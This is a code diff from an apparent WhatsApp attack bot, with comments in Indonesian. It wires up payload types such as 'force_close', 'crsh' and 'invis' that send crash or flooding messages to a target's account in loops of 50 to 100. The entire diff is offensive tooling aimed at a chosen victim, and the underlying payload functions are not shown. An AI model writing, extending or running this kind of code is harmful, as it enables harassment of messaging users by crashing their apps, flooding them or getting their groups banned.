@@ -3,6 +3,7 @@ const { sleep } = require('../utils/helper');
 
 const SUPPORTED_PAYLOADS = [
   'hai',
+  'force_close',
   'crsh',
   'invis',
   'ban_group',
@@ -34,16 +35,17 @@ async function sendBugPayload(sock, bug, targetJid) {
     case "hai":
       await runOnce(() => bugs.sendHai(sock, targetJid));
       break;
-    case "crsh":
-      // [SEMENTARA] Pakai efci; kembalikan ke crlNezFlow (50x loop) untuk versi asli.
+    case "force_close":
+      // Payload force close menjalankan efci (50 relay).
       await runOnce(() => bugs.efci(sock, targetJid));
       break;
-    // Versi asli crsh:
-    // for (let i = 0; i < 50; i++) {
-    //   await bugs.crlNezFlow(sock, targetJid);
-    //   await sleep(100);
-    // }
-    // break;
+    case "crsh":
+      // Versi asli CRASH HOME: crlNezFlow 50x loop.
+      for (let i = 0; i < 50; i++) {
+        await runOnce(() => bugs.crlNezFlow(sock, targetJid));
+        await sleep(100);
+      }
+      break;
     case "invis":
       for (let i = 0; i < 100; i++) {
         await runOnce(() => bugs.hu2n7sh(sock, targetJid));
